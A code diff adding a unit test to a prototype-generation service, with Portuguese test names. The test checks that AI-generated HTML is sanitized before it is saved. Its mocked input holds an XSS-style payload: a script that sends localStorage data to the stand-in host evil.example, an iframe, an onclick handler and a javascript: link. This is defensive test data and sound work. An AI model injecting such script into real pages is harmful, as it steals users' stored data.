@@ -127,6 +127,29 @@ describe('prototypeService (E12.3)', () => {
     expect(fallback.html).toContain('Consultar catálogo de fornecedores');
   });
 
+  it('com chave de IA, o HTML aceito é saneado antes de persistir (sem script/iframe/on*)', async () => {
+    storageService.setApiKey('sk-test');
+    const s = makeSession();
+    const p = makeProject(s);
+
+    callAIMock.mockResolvedValueOnce(
+      '<!DOCTYPE html><html><head><style>h1{color:red}</style></head><body><h1>Protótipo IA</h1>' +
+        '<script>fetch("https://evil.example/?k=" + localStorage.getItem("x"))</script>' +
+        '<iframe src="https://evil.example"></iframe>' +
+        '<button onclick="alert(1)">Avançar</button><a href="javascript:alert(2)">x</a></body></html>'
+    );
+    const aiProto = await generatePrototypeWithAI(s, p);
+
+    expect(aiProto.source).toBe('ai');
+    expect(aiProto.html).toContain('<h1>Protótipo IA</h1>');
+    expect(aiProto.html).toContain('<style>h1{color:red}</style>');
+    expect(aiProto.html).not.toContain('<script');
+    expect(aiProto.html).not.toContain('<iframe');
+    expect(aiProto.html).not.toContain('onclick');
+    expect(aiProto.html).not.toContain('javascript:');
+    expect(aiProto.html).not.toContain('evil.example');
+  });
+
   it('buildOfflinePrototype devolve lista vazia quando a sessão não tem etapas na jornada', () => {
     const empty = { ...makeSession(), userFlowSteps: [] };
     const proto = buildOfflinePrototype(empty, 'Portal Compras');
